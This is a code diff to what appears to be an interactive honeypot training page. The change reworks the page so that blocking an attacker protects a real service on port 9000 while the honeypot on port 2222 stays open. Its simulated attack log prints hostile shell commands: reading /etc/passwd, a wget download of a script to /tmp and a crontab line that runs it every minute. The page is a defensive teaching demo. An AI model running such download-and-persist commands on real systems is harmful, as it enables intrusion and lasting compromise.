@@ -307,7 +307,8 @@ button.pill:hover{color:var(--text);border-color:var(--muted)}
 
           <!-- wires -->
           <path id="w1" class="wire flow" d="M 205 150 L 420 150"/>
-          <path id="w2" class="wire flow" d="M 580 150 L 720 150"/>
+          <path id="w2" class="wire flow" d="M 588 134 L 712 73"/>
+          <path id="w3" class="wire flow" d="M 588 166 L 712 223"/>
           <g id="packets"></g>
 
           <!-- attacker -->
@@ -334,19 +335,27 @@ button.pill:hover{color:var(--text);border-color:var(--muted)}
           <text x="500" y="244" text-anchor="middle" class="lbl-k">Firewall</text>
           <text x="500" y="264" text-anchor="middle" class="lbl-sub" id="fwSub">No rule for 10.77.0.2</text>
 
-          <!-- honeypot port -->
-          <g transform="translate(720 106)">
-            <rect class="node-box" id="p1Box" width="250" height="88" rx="12"/>
-            <rect id="p1Stripe" x="0" y="0" width="5" height="88" rx="2" fill="#36d399"/>
+          <!-- honeypot: the trap, always open and recording -->
+          <g transform="translate(712 32)">
+            <rect class="node-box" id="p1Box" width="256" height="82" rx="12"/>
+            <rect id="p1Stripe" x="0" y="0" width="5" height="82" rx="2" fill="#b18cff"/>
             <text x="22" y="26" class="lbl-k">Honeypot · port 2222</text>
-            <text x="22" y="56" class="lbl-big" id="p1State" fill="#36d399">ACCEPTING</text>
-            <text x="22" y="76" class="lbl-sub" id="p1Sub">Receives the attack</text>
+            <text x="22" y="54" class="lbl-big" id="p1State" fill="#b18cff">OPEN</text>
+            <text x="22" y="74" class="lbl-sub" id="p1Sub">Always recording the attacker</text>
+          </g>
+          <!-- real production service: the only thing the block protects -->
+          <g transform="translate(712 182)">
+            <rect class="node-box" id="rsBox" width="256" height="82" rx="12"/>
+            <rect id="rsStripe" x="0" y="0" width="5" height="82" rx="2" fill="#ffc53d"/>
+            <text x="22" y="26" class="lbl-k">Real service · port 9000</text>
+            <text x="22" y="54" class="lbl-big" id="rsState" fill="#ffc53d">EXPOSED</text>
+            <text x="22" y="74" class="lbl-sub" id="rsSub">Your production app</text>
           </g>
         </svg>
       </div>
       <div class="stats">
         <div class="stat"><div class="k">Block list</div><div class="v" id="stBlock" style="color:var(--ok)">Not blocked</div><div class="s" id="stBlockS">No entry for 10.77.0.2</div></div>
-        <div class="stat"><div class="k">Packets dropped</div><div class="v num" id="stDrops">0</div><div class="s">Firewall counter on 2222</div></div>
+        <div class="stat"><div class="k">Packets dropped</div><div class="v num" id="stDrops">0</div><div class="s">On the real service (9000)</div></div>
         <div class="stat"><div class="k">Block expires</div><div class="v num" id="stExp">—</div><div class="s" id="stExpS">Nothing to expire</div></div>
         <div class="stat"><div class="k">Last attack</div><div class="v" id="stLast">None yet</div><div class="s" id="stLastS">Run step 1 to start</div></div>
       </div>
@@ -480,16 +489,19 @@ async function simulate(id){
   switch(id){
     case "attack2222": {
       await wait(SIM_ATTACK_MS);
-      if(SIM.blocked){
-        SIM.drops += 6 + Math.floor(Math.random()*4);
-        return {tone:"ok", summary:"BLOCKED: attacker could not reach port 2222",
-          command:"sudo ~/backup/lab_attack_2222.sh",
-          output:`[${ts}] connecting to 10.77.0.1:2222 as root …\nssh: connect to host 10.77.0.1 port 2222: Connection timed out\n[check] 10.77.0.2 present in block list at attack time: yes\nverdict: BLOCKED`};
-      }
       SIM.attacked = true;
-      return {tone:"warn", summary:"Attacker got in on port 2222",
+      return {tone:"warn", summary:"Attacker got into the honeypot (port 2222)",
         command:"sudo ~/backup/lab_attack_2222.sh",
-        output:`[${ts}] connecting to 10.77.0.1:2222 as root …\nroot@svr04:~# uname -a\nLinux svr04 3.2.0-4-amd64 #1 SMP Debian 3.2.68-1 x86_64 GNU/Linux\nroot@svr04:~# cat /etc/passwd | head -3\nroot@svr04:~# wget http://10.77.0.2/x.sh -O /tmp/x.sh\nroot@svr04:~# echo '* * * * * /tmp/x.sh' | crontab -\n[check] fake hostname "svr04" seen in output\nverdict: GOT IN`};
+        output:`[${ts}] connecting to 172.30.0.1:2222 as root …\nroot@svr04:~# uname -a\nLinux svr04 3.2.0-4-amd64 #1 SMP Debian 3.2.68-1 x86_64 GNU/Linux\nroot@svr04:~# cat /etc/passwd | head -3\nroot@svr04:~# wget http://10.77.0.2/x.sh -O /tmp/x.sh\nroot@svr04:~# echo '* * * * * /tmp/x.sh' | crontab -\n[check] fake hostname "svr04" seen in output\nverdict: GOT IN (the honeypot stays open on purpose — we keep watching)`};
+    }
+    case "realcheck": {
+      await wait(450);
+      if(SIM.blocked) return {tone:"ok", summary:"PROTECTED: real service (9000) drops the blocked attacker",
+        command:"ip netns exec attacker curl http://10.77.0.1:9000/",
+        output:"curl: (28) Connection timed out after 4000 ms\nHTTP 000 from 10.77.0.1:9000\n10.77.0.2 is blocked, so the real service drops it — while the honeypot keeps recording."};
+      return {tone:"info", summary:"Real service (port 9000) is REACHABLE by the attacker",
+        command:"ip netns exec attacker curl http://10.77.0.1:9000/",
+        output:"HTTP 200 from 10.77.0.1:9000\nACME Corp — Production Portal\nThe production service is open to everyone. Block the attacker, then check again."};
     }
     case "analyze": {
       await wait(700);
@@ -499,21 +511,21 @@ async function simulate(id){
     }
     case "block": {
       await wait(350);
-      if(SIM.blocked) return {tone:"info", summary:"Already blocked, nothing changed", command:`ssh -i ~/.ssh/block_key lab-fw block ${LAB_IP}`, output:`${LAB_IP} is already in the block list.`};
-      SIM.blocked = true; SIM.drops = 0; SIM.expiresAt = Date.now() + 60*60*1000;
-      return {tone:"ok", summary:"Blocked 10.77.0.2 on port 2222", command:`ssh -i ~/.ssh/block_key lab-fw block ${LAB_IP}`, output:`added ${LAB_IP} to honeycomb_block (timeout 3600s)\nrule: tcp dport 2222 ip saddr @honeycomb_block drop`};
+      if(SIM.blocked) return {tone:"info", summary:"Already blocked, nothing changed", command:`sudo ipset add honeycomb-block ${LAB_IP} -exist`, output:`${LAB_IP} is already in the block list.`};
+      SIM.blocked = true; SIM.drops = 0; SIM.expiresAt = Date.now() + 7*24*60*60*1000;
+      return {tone:"ok", summary:"Blocked 10.77.0.2 — the real service (9000) now drops it", command:`sudo ipset add honeycomb-block ${LAB_IP} -exist`, output:`added ${LAB_IP} to honeycomb-block (timeout 604800s)\nThe honeypot stays open and keeps recording; only the real service refuses this IP.`};
     }
     case "verify": {
       await wait(350);
-      if(!SIM.blocked) return {tone:"bad", summary:"NOT BLOCKED: 10.77.0.2 is not in the block list", command:"sudo nft list set inet filter honeycomb_block", output:"elements = { }"};
-      if(SIM.drops === 0) return {tone:"ok", summary:"BLOCKED, no attack attempted yet (0 packets)", command:"sudo nft list set inet filter honeycomb_block", output:`elements = { ${LAB_IP} timeout 1h }\ncounter packets 0 bytes 0`};
-      return {tone:"ok", summary:`BLOCKED, ${SIM.drops} packets dropped`, command:"sudo nft list set inet filter honeycomb_block", output:`elements = { ${LAB_IP} timeout 1h }\ncounter packets ${SIM.drops} bytes ${SIM.drops*60}`};
+      if(!SIM.blocked) return {tone:"warn", summary:"Attacker is not blocked yet", command:"attacker → curl 9000 + connect 2222", output:"real service  10.77.0.1:9000  -> HTTP 200  (reachable)\nhoneypot      172.30.0.1:2222 -> OPEN (still recording)"};
+      SIM.drops += 6;
+      return {tone:"ok", summary:"PROVEN: real service blocked, honeypot still open", command:"attacker → curl 9000 + connect 2222", output:"real service  10.77.0.1:9000  -> HTTP 000  (dropped)\nhoneypot      172.30.0.1:2222 -> OPEN (still recording)"};
     }
     case "unblock": {
       await wait(350);
-      if(!SIM.blocked) return {tone:"info", summary:"Already not blocked, nothing to undo", command:`ssh -i ~/.ssh/block_key lab-fw unblock ${LAB_IP}`, output:`${LAB_IP} was not in the block list.`};
+      if(!SIM.blocked) return {tone:"info", summary:"Already not blocked, nothing to undo", command:`sudo ipset del honeycomb-block ${LAB_IP}`, output:`${LAB_IP} was not in the block list.`};
       SIM.blocked = false; SIM.expiresAt = null;
-      return {tone:"ok", summary:"Unblocked 10.77.0.2 on port 2222", command:`ssh -i ~/.ssh/block_key lab-fw unblock ${LAB_IP}`, output:`removed ${LAB_IP} from honeycomb_block`};
+      return {tone:"ok", summary:"Unblocked 10.77.0.2 — real service reachable again", command:`sudo ipset del honeycomb-block ${LAB_IP}`, output:`removed ${LAB_IP} from honeycomb-block`};
     }
     case "attack2223": {
       await wait(SIM_ATTACK_MS);
@@ -570,18 +582,20 @@ const ICONS = {
   trap:'<svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linejoin="round"><path d="M12 2l8 4.5v9L12 20l-8-4.5v-9z"/><circle cx="12" cy="11" r="2.5"/></svg>'
 };
 const ACTIONS = [
-  {id:"attack2222", n:1, title:"Launch the attack", sub:"brute-force + shell", desc:"The attacker brute-forces SSH, logs in, runs recon, downloads a file and plants an SSH key — all on the honeypot.", btn:"Run attack", cls:"c-att", icon:"attack", est:20, target:"p1"},
+  {id:"attack2222", n:1, title:"Launch the attack", sub:"brute-force + shell", desc:"The attacker brute-forces SSH, logs in, runs recon, downloads a file and plants an SSH key — all inside the honeypot.", btn:"Run attack", cls:"c-att", icon:"attack", est:20, target:"p1"},
   {id:"analyze",   n:2, title:"Analyze attack",   sub:"copy log + pipeline", desc:"Scores the captured log: evidence, points and the final decision.", btn:"Analyze (score)", cls:"c-info", icon:"analyze", est:1},
-  {id:"block",     n:3, title:"Block attacker",   sub:"restricted SSH key", desc:"Adds 10.77.0.2 to the block list. Port 2222 will drop its packets.", btn:"Block 10.77.0.2", cls:"c-bad", icon:"block", est:1},
-  {id:"verify",    n:4, title:"Verify block",     sub:"firewall counter", desc:"Reads the firewall counter to prove packets were really dropped.", btn:"Verify", cls:"c-ok", icon:"verify", est:1},
-  {id:"unblock",   n:5, title:"Unblock (rollback)", sub:"one command", desc:"Removes 10.77.0.2 from the block list with one command.", btn:"Unblock 10.77.0.2", cls:"c-warn", icon:"unblock", est:1}
+  {id:"block",     n:3, title:"Block attacker",   sub:"ipset · real service", desc:"Adds 10.77.0.2 to the block list. Only the real service (port 9000) drops it — the honeypot stays open.", btn:"Block 10.77.0.2", cls:"c-bad", icon:"block", est:1},
+  {id:"realcheck", n:4, title:"Check real service", sub:"attacker → 9000", desc:"The attacker tries the real production service on port 9000: reachable before the block, dropped after.", btn:"Check real service", cls:"c-ok", icon:"verify", est:1},
+  {id:"verify",    n:5, title:"Verify both",      sub:"9000 blocked · 2222 open", desc:"Proves the real service drops the attacker while the honeypot stays open and recording.", btn:"Verify", cls:"c-ok", icon:"verify", est:1},
+  {id:"unblock",   n:6, title:"Unblock (rollback)", sub:"one command", desc:"Removes 10.77.0.2 from the block list — the real service is reachable again.", btn:"Unblock 10.77.0.2", cls:"c-warn", icon:"unblock", est:1}
 ];
 const STEPS = [
-  {a:"attack2222", t:"Attacker gets in",       cap:"The attacker logs in to port 2222 and runs commands."},
+  {a:"attack2222", t:"Attacker gets in",       cap:"The attacker logs in to the honeypot and runs commands."},
   {a:"analyze",    t:"Score the evidence",     cap:"The pipeline reads the captured log and scores it."},
+  {a:"realcheck",  t:"Real service exposed",   cap:"Right now the attacker can also reach the real service on 9000."},
   {a:"block",      t:"Block the attacker",     cap:"The score crosses the line, so 10.77.0.2 is blocked."},
-  {a:"attack2222", t:"Attack again: refused",  cap:"Same attack on 2222. This time it cannot get in."},
-  {a:"verify",     t:"Prove the drop",         cap:"The firewall counter shows packets were really dropped."},
+  {a:"realcheck",  t:"Real service protected", cap:"The real service now drops the attacker — the honeypot stays open."},
+  {a:"verify",     t:"Prove it",               cap:"9000 drops the attacker; the honeypot on 2222 is still reachable."},
   {a:"unblock",    t:"Roll back",              cap:"One command removes the block."}
 ];
 const byId = Object.fromEntries(ACTIONS.map(a => [a.id, a]));
@@ -628,15 +642,23 @@ function renderStatus(){
   $("fwIcon").innerHTML = b ? '<path d="M-14 -16 l28 28 M14 -16 l-28 28"/>' : '<path d="M-14 -4 l9 9 l19 -20"/>';
   $("fwState").textContent = b ? "BLOCKING" : "OPEN";
   $("fwState").setAttribute("fill", fwC); $("fwState").style.fill = fwC;
-  $("fwSub").textContent = b ? `Dropping 10.77.0.2 → 2222` : "No rule for 10.77.0.2";
-  $("p1State").textContent = b ? "DROPPING" : "ACCEPTING";
-  $("p1State").setAttribute("fill", fwC);
-  $("p1Stripe").setAttribute("fill", fwC);
-  $("p1Sub").textContent = b ? "Packets from 10.77.0.2 are dropped" : "Stands for the real service";
-  $("w2").setAttribute("class", "wire " + (b ? "cut" : "flow"));
+  $("fwSub").textContent = b ? "Dropping 10.77.0.2 → real service only" : "No rule for 10.77.0.2";
+  // honeypot: always open, always recording (never blocked)
+  $("p1State").textContent = "OPEN";
+  $("p1State").setAttribute("fill", "#b18cff");
+  $("p1Stripe").setAttribute("fill", "#b18cff");
+  $("p1Sub").textContent = "Always recording the attacker";
+  $("w2").setAttribute("class", "wire flow");
+  // real service: exposed to the attacker until the block, then protected
+  const rsC = b ? "#36d399" : "#ffc53d";
+  $("rsState").textContent = b ? "PROTECTED" : "EXPOSED";
+  $("rsState").setAttribute("fill", rsC);
+  $("rsStripe").setAttribute("fill", rsC);
+  $("rsSub").textContent = b ? "Attacker dropped on port 9000" : "Reachable by the attacker too";
+  $("w3").setAttribute("class", "wire " + (b ? "cut" : "flow"));
   $("stBlock").textContent = b ? "BLOCKED" : "Not blocked";
   $("stBlock").style.color = b ? "var(--bad)" : "var(--ok)";
-  $("stBlockS").textContent = b ? "10.77.0.2 · port 2222 only" : "No entry for 10.77.0.2";
+  $("stBlockS").textContent = b ? "10.77.0.2 · real service (9000)" : "No entry for 10.77.0.2";
   $("stDrops").textContent = status.drops ?? 0;
   $("stDrops").style.color = status.drops > 0 ? "var(--bad)" : "var(--text)";
   if(b && status.expiresAt){ $("stExp").textContent = fmtLeft(status.expiresAt - Date.now()); $("stExpS").textContent = "Then removed automatically"; }
@@ -664,7 +686,7 @@ function firePacket(target){
   g.appendChild(c);
   const p1 = $("w1"), p2 = target === "p1" ? $("w2") : $("w3");
   const L1 = p1.getTotalLength(), L2 = p2.getTotalLength();
-  const blockedHere = target === "p1" && status.blocked;
+  const blockedHere = false;  // honeypot stays open; the block only hits the real service
   const T1 = 700, T2 = 600; let t0 = null;
   function frame(ts){
     if(!t0) t0 = ts; const t = ts - t0;
@@ -759,7 +781,7 @@ const PIPE = [
   {n:"Rules",    d:"Each B-rule adds points"},
   {n:"Score",    d:"Points summed, out of 100"},
   {n:"Decision", d:"Block or keep observing"},
-  {n:"Firewall", d:"Drops 10.77.0.2 on 2222"}
+  {n:"Firewall", d:"Drops the attacker on the real service only"}
 ];
 const pipeState = PIPE.map(() => "");
 function renderPipe(){
@@ -801,9 +823,9 @@ function renderFinale(){
   if(!done) return;
   const card = (tone,k,v,s) => `<div class="fc ${tone}"><div class="k">${k}</div><div class="v">${v}</div><div class="s">${s}</div></div>`;
   $("finale").innerHTML =
-    card("warn","Before the block", "Got in", FACTS.before ? `Logged in to port 2222 in ${FACTS.before.toFixed(1)} s` : "Logged in to port 2222") +
     card("bad","Analysis", FACTS.score ? `Score ${FACTS.score.score}` : "Scored", FACTS.score ? FACTS.score.decision : "Evidence collected") +
-    card("ok","After the block", "Refused", FACTS.drops != null ? `${FACTS.drops} packets dropped by the firewall` : "Port 2222 dropped the attacker") +
+    card("ok","Real service", "Protected", FACTS.drops != null ? `${FACTS.drops} packets dropped on port 9000` : "Port 9000 drops the attacker") +
+    card("info","Honeypot", "Still open", "Keeps recording after the block") +
     card("ok","Rollback", "One command", FACTS.rollback ? `Unblocked in ${FACTS.rollback.toFixed(1)} s` : "Block removed cleanly");
 }
 
